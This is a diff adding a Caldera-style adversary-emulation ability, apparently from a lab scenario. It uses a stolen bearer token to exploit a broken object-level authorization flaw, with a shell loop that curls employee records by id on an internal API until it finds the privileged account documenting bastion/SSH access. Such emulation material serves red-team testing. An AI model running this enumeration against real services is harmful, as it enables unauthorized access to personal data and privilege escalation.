@@ -1,0 +1,32 @@
+- requirements:
+  - module: plugins.stockpile.app.requirements.paw_provenance
+    relationship_match:
+    - source: corp.token
+      edge: ''
+      target: ''
+  name: "BYOD Pivot - Enumerate employees for BOLA (find target)"
+  description: >-
+    The stolen token is valid for any employee_id, not just the one it
+    was issued to (BOLA / OWASP API1:2023), so walk the id range and
+    identify which record is the privileged one - the only record that
+    carries a "notes" field documenting bastion/SSH access.
+  tactic: discovery
+  technique_id: T1087
+  technique_name: Account Discovery
+  executors:
+  - cleanup: []
+    timeout: 120
+    platform: linux
+    name: sh
+    payloads: []
+    parsers:
+    - module: plugins.stockpile.app.parsers.basic
+      parserconfigs:
+      - source: corp.target_employee_id
+        edge: ''
+        target: ''
+    command: >-
+      for i in $(seq 100 160); do r=$(curl --noproxy "*" -s -H "Authorization: Bearer
+      #{corp.token}" http://api-server:5000/api/v1/employees/$i/records);
+      if echo "$r" | grep -q '"notes"'; then echo $i; break; fi; done
+  id: 98d5748e-bac1-40e5-ac71-a2b7c6ac2186
